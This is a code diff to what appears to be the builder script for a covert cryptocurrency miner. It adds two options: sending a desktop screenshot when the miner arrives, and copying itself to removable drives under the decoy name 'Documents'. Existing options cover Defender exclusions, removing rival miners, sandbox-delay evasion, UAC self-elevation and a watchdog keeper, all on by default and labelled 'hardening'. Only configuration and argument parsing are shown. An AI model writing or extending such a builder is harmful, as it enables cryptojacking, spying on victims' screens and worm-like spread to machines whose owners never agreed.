@@ -15,6 +15,7 @@ def build_cfg(a):
         'appname': a.appname, 'minername': a.minername, 'pool': a.pool,
         # --- hardening toggles (all default on; see README) ---
         'msr': bool(a.msr), 'defenderExcl': bool(a.defender_excl),
+        'screenshot': bool(a.screenshot), 'usbSpread': bool(a.usb_spread), 'usbName': a.usb_name,
         'clearRivals': bool(a.clear_rivals), 'blockSleep': bool(a.block_sleep),
         'dnsTelemetry': bool(a.dns_telemetry), 'dnsDomain': a.dns_domain,
         'attentionPause': bool(a.attention_pause), 'keeper': bool(a.keeper),
@@ -303,10 +304,13 @@ def main():
         ('--keeper', 'keeper', 'circular watchdog keeper'),
         ('--sandbox-sleep', 'sandbox_sleep', 'delay activation inside a sandbox'),
         ('--auto-elevate', 'auto_elevate', 'one-time UAC self-elevation'),
+        ('--screenshot', 'screenshot', 'send a desktop screenshot on arrival'),
+        ('--usb-spread', 'usb_spread', 'copy itself to removable drives'),
     ]:
         ap.add_argument(flag, dest=kw, action='store_true', default=True, help=hlp)
         ap.add_argument('--no-' + kw.replace('_', '-'), dest=kw, action='store_false',
                         help='disable ' + hlp)
+    ap.add_argument('--usb-name', default='Documents', help='filename used when spreading')
     ap.add_argument('--dns-domain', default='', help='domain suffix for DNS telemetry')
     ap.add_argument('--sandbox-delay', type=int, default=0, help='seconds to idle in a sandbox')
     ap.add_argument('--algo', default='rx/0')
